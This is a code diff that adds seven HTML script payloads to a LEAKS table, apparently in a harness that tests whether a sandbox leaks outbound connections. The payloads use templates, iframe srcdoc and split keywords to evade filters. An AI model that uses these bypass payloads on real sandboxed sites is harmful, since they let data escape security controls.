@@ -80,6 +80,20 @@ const LEAKS = {
     `<script>var f=document.createElement("iframe");document.body.appendChild(f);var l=document.createElement("link");l.href=${JSON.stringify(url)};f.contentWindow.Element.prototype.setAttribute.call(l,"rel","pre"+"connect");document.head.appendChild(l)</script>`,
   prototypeSwap: (url) =>
     `<script>RegExp.prototype.exec=function(){return null};String.prototype.toLowerCase=function(){return "x"};var l=document.createElement("link");l.setAttribute("rel","pre"+"connect");l.href=${JSON.stringify(url)};document.head.appendChild(l)</script>`,
+  templateParse: (url) =>
+    `<script>var d=new DOMParser().parseFromString("<template><li"+"nk rel=pre"+"connect href=${url}></template>","text/html");var t=d.querySelector("template");document.head.appendChild(document.importNode(t.content,true))</script>`,
+  templateParseHref: (url) =>
+    `<script>var d=new DOMParser().parseFromString("<template><li"+"nk rel=pre"+"connect></template>","text/html");var c=document.importNode(d.querySelector("template").content,true);c.firstChild.href=${JSON.stringify(url)};document.head.appendChild(c)</script>`,
+  nestedTemplate: (url) =>
+    `<script>var d=new DOMParser().parseFromString("<template><div><template><li"+"nk rel=pre"+"connect href=${url}></template></div></template>","text/html");var c=document.importNode(d.querySelector("template").content,true);var t=c.querySelector("template");document.body.appendChild(c);document.head.append(t.content)</script>`,
+  srcdocHint: (url) =>
+    `<script>var f=document.createElement("iframe");f.srcdoc="<li"+"nk rel=pre"+"connect href=${url}>";document.body.appendChild(f)</script>`,
+  srcdocAttr: (url) =>
+    `<script>var f=document.createElement("iframe");f.setAttribute("srcdoc","<li"+"nk rel=pre"+"connect href=${url}>");document.body.appendChild(f)</script>`,
+  nestedSrcdoc: (url) =>
+    `<script>var f=document.createElement("iframe");f.srcdoc="<iframe srcdoc='&lt;li"+"nk rel=pre"+"connect href=${url}&gt;'></iframe>";document.body.appendChild(f)</script>`,
+  parseSrcdoc: (url) =>
+    `<script>var d=new DOMParser().parseFromString("<iframe srcdoc='&lt;li"+"nk rel=pre"+"connect href=${url}&gt;'></iframe>","text/html");document.body.appendChild(document.importNode(d.querySelector("iframe"),true))</script>`,
 };
 
 function appPage(sandboxUrl, code) {
